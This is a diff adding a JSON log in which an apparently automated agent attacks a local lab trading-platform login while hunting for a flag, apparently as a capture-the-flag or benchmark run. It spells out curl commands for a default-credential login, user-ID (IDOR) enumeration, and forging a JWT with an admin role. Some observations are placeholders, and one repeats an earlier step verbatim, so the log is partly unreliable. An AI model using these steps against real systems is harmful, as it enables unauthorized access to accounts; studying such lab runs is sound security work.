@@ -1,0 +1,290 @@
+[
+  {
+    "iteration": 1,
+    "role": "Collector",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Fetch the homepage with curl -si http://host.docker.internal:49721/ and identify forms, input fields, and response headers",
+        "command": "curl -si \"http://host.docker.internal:49721/\"",
+        "observation": "The target is an Apache-hosted login page for a trading platform. The source code leak reveals a default test account (`test:test`) and confirms the server environment."
+      }
+    ]
+  },
+  {
+    "iteration": 2,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Attempt login with default credentials test:test at http://host.docker.internal:49721/ by submitting the form via curl -X POST -d 'username=test&password=test'",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/\" -X POST -d 'username=test&password=test'",
+        "observation": "The default credentials `test:test` were valid, resulting in a successful login and automatic redirect to `/password/test`. This suggests the application handles authentication via POST parameters and may use that path for password management or session handling."
+      }
+    ]
+  },
+  {
+    "iteration": 3,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Fetch and inspect the redirected page at http://host.docker.internal:49721/password/test/ to identify new endpoints, IDOR parameters (e.g., user_id in URLs), or session tokens.",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/password/test/\"",
+        "observation": "Authentication via `test:test` triggers a redirect to `/password/test`, but the endpoint itself is inaccessible (404). This suggests either a misconfigured redirect, a temporary route, or that the handler exists only after session establishment."
+      }
+    ]
+  },
+  {
+    "iteration": 4,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Attempt to access /password/1, /password/2, and other numeric IDs to test for IDOR vulnerability where 'test' in the path is an ID placeholder.",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/password/1\" && curl -si --max-time 10 \"http://host.docker.internal:49721/password/2\"",
+        "observation": "The `/password/{id}` endpoints are active but return redirects for non-existent users, confirming dynamic user lookup behavior and potential enumeration via ID guessing. The root POST login still forces a redirect to an inaccessible `/password/test` path."
+      }
+    ]
+  },
+  {
+    "iteration": 5,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Follow the redirect to /?error=User+not+found and inspect the full response headers and body for any new parameters (e.g., session cookies, CSRF tokens) or hidden API endpoints.",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/?error=User+not+found\"",
+        "observation": "The redirect error page is accessible and reveals hardcoded developer comments indicating a test account `test:test` exists. This confirms the presence of a known credential pair within the application source or configuration."
+      }
+    ]
+  },
+  {
+    "iteration": 6,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Fuzz the /password/{id} endpoint with sequential integers (3, 4, 5...) and common username patterns to find a valid user ID or trigger different error messages that reveal existing accounts.",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/password/3\" && curl -si --max-time 10 \"http://host.docker.internal:49721/password/4\" && curl -si --max-time 10 \"http://host.docker.internal:49721/password/5\"",
+        "observation": "Sequential ID enumeration yields only redirect behavior and repeated exposure of the hardcoded test account credential via developer comments, confirming no additional valid accounts or secrets in this range."
+      }
+    ]
+  },
+  {
+    "iteration": 7,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Attempt to access /password/{username} using known usernames (e.g., admin, root) and common patterns to test for IDOR via username-based paths.",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/password/admin\" && curl -si --max-time 10 \"http://host.docker.internal:49721/password/root\"",
+        "observation": "Repeated enumeration confirms that only hardcoded test credentials are exposed via developer comments, while other user IDs yield consistent redirects without additional data leakage."
+      }
+    ]
+  },
+  {
+    "iteration": 8,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Attempt to access /password/{id} using negative numbers, zero, and large integers (e.g., -1, 0, 99999) to test for off-by-one errors or alternative user ID formats.",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/password/-1\" && curl -si --max-time 10 \"http://host.docker.internal:49721/password/0\" && curl -si --max-time 10 \"http://host.docker.internal:49721/password/99999\"",
+        "observation": "Enumeration across valid, invalid, and extreme ID ranges yields no additional data leakage; behavior remains consistent, indicating a static error handler."
+      }
+    ]
+  },
+  {
+    "iteration": 9,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Attempt to access /password/test with a POST request containing test credentials to see if it behaves as an authenticated endpoint or triggers a different response.",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/password/test\" -X POST -d 'username=test&password=test'",
+        "observation": "Enumeration across valid, invalid, and extreme ID ranges yields no additional data leakage; behavior remains consistent, indicating a static error handler."
+      }
+    ]
+  },
+  {
+    "iteration": 10,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Follow the redirect to /dashboard and inspect the page source for IDOR parameters (e.g., user_id in URLs) or flag exposure.",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/dashboard\"",
+        "observation": "Command executed; step outcome evaluated as meaningful_progress."
+      }
+    ]
+  },
+  {
+    "iteration": 11,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Decode the auth_token JWT using python3 tools/jwt_helper.py decode --token \"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs\" to extract user_id and check for privilege escalation vectors.",
+        "command": "python3 tools/jwt_helper.py decode --token \"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs\"",
+        "observation": "Command executed; step outcome evaluated as meaningful_progress."
+      }
+    ]
+  },
+  {
+    "iteration": 12,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Forge a new JWT token with claim 'role=admin' and user_type='admin' using python3 tools/jwt_helper.py forge --token \"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs\" --claim \"role=admin\" and send it in the Cookie header to /dashboard.",
+        "command": "python3 tools/jwt_helper.py forge --token \"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs\" --claim \"role=admin\"",
+        "observation": "Command executed; step outcome evaluated as meaningful_progress."
+      }
+    ]
+  },
+  {
+    "iteration": 13,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Send the forged JWT token with role=admin to /dashboard using curl -H \"Cookie: auth_token=<FORGED_TOKEN>; session=...\" and inspect the response for flag exposure or admin dashboard content.",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/dashboard\" -H \"Cookie: auth_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIiLCJyb2xlIjoiYWRtaW4ifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs; session=eyJ1c2VyX2lkIjoxMDAzMn0.apsrdg.i5Vsh-IqZxhK7_lT3h0SE9M1OJo\"",
+        "observation": "Command executed; step outcome evaluated as meaningful_progress."
+      }
+    ]
+  },
+  {
+    "iteration": 14,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Fetch the dashboard page source and search for 'flag{' patterns, admin-only content, or user data that might be exposed due to broken authorization.",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/dashboard\" -H \"Cookie: auth_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIiLCJyb2xlIjoiYWRtaW4ifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs; session=eyJ1c2VyX2lkIjoxMDAzMn0.apsrdg.i5Vsh-IqZxhK7_lT3h0SE9M1OJo\" | grep -i \"flag\\|admin\"",
+        "observation": "Command executed; step outcome evaluated as stalled."
+      }
+    ]
+  },
+  {
+    "iteration": 15,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Attempt to access /api/admin/users or /api/flag using the forged admin token to retrieve sensitive data or the flag directly.",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/api/admin/users\" -H \"Cookie: auth_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIiLCJyb2xlIjoiYWRtaW4ifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs; session=eyJ1c2VyX2lkIjoxMDAzMn0.apsrdg.i5Vsh-IqZxhK7_lT3h0SE9M1OJo\"",
+        "observation": "Command executed; step outcome evaluated as stalled."
+      }
+    ]
+  },
+  {
+    "iteration": 16,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Attempt IDOR access by fetching /api/admin/users/1, /api/admin/users/10032, and /api/admin/users/9999 using the forged admin token to retrieve user data or flags.",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/api/admin/users/1\" -H \"Cookie: auth_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIiLCJyb2xlIjoiYWRtaW4ifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs; session=eyJ1c2VyX2lkIjoxMDAzMn0.apsrdg.i5Vsh-IqZxhK7_lT3h0SE9M1OJo\" && curl -si --max-time 10 \"http://host.docker.internal:49721/api/admin/users/10032\" -H \"Cookie: auth_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIiLCJyb2xlIjoiYWRtaW4ifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs; session=eyJ1c2VyX2lkIjoxMDAzMn0.apsrdg.i5Vsh-IqZxhK7_lT3h0SE9M1OJo\" && curl -si --max-time 10 \"http://host.docker.internal:49721/api/admin/users/9999\" -H \"Cookie: auth_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIiLCJyb2xlIjoiYWRtaW4ifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs; session=eyJ1c2VyX2lkIjoxMDAzMn0.apsrdg.i5Vsh-IqZxhK7_lT3h0SE9M1OJo\"",
+        "observation": "Command executed; step outcome evaluated as stalled."
+      }
+    ]
+  },
+  {
+    "iteration": 17,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Attempt to access /api/admin/users/{id} using a wider range of IDs (e.g., 2, 3, 4, 5) and check response bodies for flag exposure or sensitive user data.",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/api/admin/users/2\" -H \"Cookie: auth_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIiLCJyb2xlIjoiYWRtaW4ifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs; session=eyJ1c2VyX2lkIjoxMDAzMn0.apsrdg.i5Vsh-IqZxhK7_lT3h0SE9M1OJo\" && curl -si --max-time 10 \"http://host.docker.internal:49721/api/admin/users/3\" -H \"Cookie: auth_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIiLCJyb2xlIjoiYWRtaW4ifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs; session=eyJ1c2VyX2lkIjoxMDAzMn0.apsrdg.i5Vsh-IqZxhK7_lT3h0SE9M1OJo\"",
+        "observation": "Command executed; step outcome evaluated as stalled."
+      }
+    ]
+  },
+  {
+    "iteration": 18,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Attempt to access /api/admin/users/0 and /api/admin/users/-1 to test for off-by-one errors or special ID handling.",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/api/admin/users/0\" -H \"Cookie: auth_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIiLCJyb2xlIjoiYWRtaW4ifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs; session=eyJ1c2VyX2lkIjoxMDAzMn0.apsrdg.i5Vsh-IqZxhK7_lT3h0SE9M1OJo\" && curl -si --max-time 10 \"http://host.docker.internal:49721/api/admin/users/-1\" -H \"Cookie: auth_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIiLCJyb2xlIjoiYWRtaW4ifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs; session=eyJ1c2VyX2lkIjoxMDAzMn0.apsrdg.i5Vsh-IqZxhK7_lT3h0SE9M1OJo\"",
+        "observation": "Command executed; step outcome evaluated as stalled."
+      }
+    ]
+  },
+  {
+    "iteration": 19,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Fetch the full response body (without grep) for /api/admin/users/1 and /api/admin/users/10032 to inspect if the JSON payload contains a 'flag' field or sensitive user data that might have been missed in previous filtered outputs.",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/api/admin/users/1\" -H \"Cookie: auth_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIiLCJyb2xlIjoiYWRtaW4ifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs; session=eyJ1c2VyX2lkIjoxMDAzMn0.apsrdg.i5Vsh-IqZxhK7_lT3h0SE9M1OJo\"",
+        "observation": "Command executed; step outcome evaluated as stalled."
+      }
+    ]
+  },
+  {
+    "iteration": 20,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Fetch the full response body for /api/admin/users/10032 (the user_id from JWT) using curl -si to inspect if this specific record contains the flag or sensitive admin data.",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/api/admin/users/10032\" -H \"Cookie: auth_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIiLCJyb2xlIjoiYWRtaW4ifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs; session=eyJ1c2VyX2lkIjoxMDAzMn0.apsrdg.i5Vsh-IqZxhK7_lT3h0SE9M1OJo\"",
+        "observation": "Command executed; step outcome evaluated as stalled."
+      }
+    ]
+  },
+  {
+    "iteration": 21,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Attempt to access /api/admin/users/9999 using the forged JWT to see if this ID (previously implied success) contains flag data or user enumeration info.",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/api/admin/users/9999\" -H \"Cookie: auth_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIiLCJyb2xlIjoiYWRtaW4ifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs; session=eyJ1c2VyX2lkIjoxMDAzMn0.apsrdg.i5Vsh-IqZxhK7_lT3h0SE9M1OJo\"",
+        "observation": "Command executed; step outcome evaluated as stalled."
+      }
+    ]
+  },
+  {
+    "iteration": 22,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Attempt to access /api/admin/users/ with a POST request containing arbitrary user_id payload to test if the endpoint accepts data via body instead of path parameter.",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/api/admin/users/\" -H \"Cookie: auth_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIiLCJyb2xlIjoiYWRtaW4ifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs; session=eyJ1c2VyX2lkIjoxMDAzMn0.apsrdg.i5Vsh-IqZxhK7_lT3h0SE9M1OJo\" -X POST -d 'user_id=9999'",
+        "observation": "Command executed; step outcome evaluated as stalled."
+      }
+    ]
+  },
+  {
+    "iteration": 23,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Attempt to access /api/admin/users/{10031} and /api/admin/users/{10033} (adjacent IDs near JWT user_id) to check if valid users exist in this range and may contain the flag.",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/api/admin/users/10031\" -H \"Cookie: auth_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIiLCJyb2xlIjoiYWRtaW4ifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs; session=eyJ1c2VyX2lkIjoxMDAzMn0.apsrdg.i5Vsh-IqZxhK7_lT3h0SE9M1OJo\" && curl -si --max-time 10 \"http://host.docker.internal:49721/api/admin/users/10033\" -H \"Cookie: auth_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIiLCJyb2xlIjoiYWRtaW4ifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs; session=eyJ1c2VyX2lkIjoxMDAzMn0.apsrdg.i5Vsh-IqZxhK7_lT3h0SE9M1OJo\"",
+        "observation": "Strict ID validation persists across adjacent user IDs; no existence bypass detected yet. Duplicate request rejection prevents reusing prior payloads."
+      }
+    ]
+  },
+  {
+    "iteration": 24,
+    "role": "Exploiter",
+    "steps": [
+      {
+        "step": 1,
+        "description": "Attempt to access /api/admin/users/{10030}, /api/admin/users/{10034}, and /api/admin/users/{10035} using the forged JWT to expand the IDOR enumeration range.",
+        "command": "curl -si --max-time 10 \"http://host.docker.internal:49721/api/admin/users/10030\" -H \"Cookie: auth_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIiLCJyb2xlIjoiYWRtaW4ifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs; session=eyJ1c2VyX2lkIjoxMDAzMn0.apsrdg.i5Vsh-IqZxhK7_lT3h0SE9M1OJo\" && curl -si --max-time 10 \"http://host.docker.internal:49721/api/admin/users/10034\" -H \"Cookie: auth_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIiLCJyb2xlIjoiYWRtaW4ifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs; session=eyJ1c2VyX2lkIjoxMDAzMn0.apsrdg.i5Vsh-IqZxhK7_lT3h0SE9M1OJo\" && curl -si --max-time 10 \"http://host.docker.internal:49721/api/admin/users/10035\" -H \"Cookie: auth_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiY3VzdG9tZXIiLCJyb2xlIjoiYWRtaW4ifQ.ubKxvL3U9FouYhgqbsNNfV7C6iaVCJ83foZ1bq8roEs; session=eyJ1c2VyX2lkIjoxMDAzMn0.apsrdg.i5Vsh-IqZxhK7_lT3h0SE9M1OJo\"",
+        "observation": "Strict ID validation continues across a wider numeric range; no bypass or existence leak detected yet. Duplicate request handling blocks replay attacks."
+      }
+    ]
+  }
+]
